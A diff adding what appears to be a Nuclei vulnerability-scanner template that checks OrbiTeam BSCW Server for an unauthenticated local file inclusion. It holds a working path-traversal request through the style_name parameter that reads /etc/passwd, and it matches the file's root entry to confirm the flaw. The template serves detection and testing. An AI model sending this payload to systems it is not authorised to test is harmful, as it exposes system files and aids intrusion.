@@ -1,0 +1,26 @@
+id: orbiteam-bscw-server-lfi
+info:
+  name: OrbiTeam BSCW Server - Local File Inclusion
+  severity: high
+  tags:
+  - bscw
+  - orbiteam
+  - lfi
+  - unauth
+  - packetstorm
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/pub/bscw.cgi/30?op=theme&style_name=../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
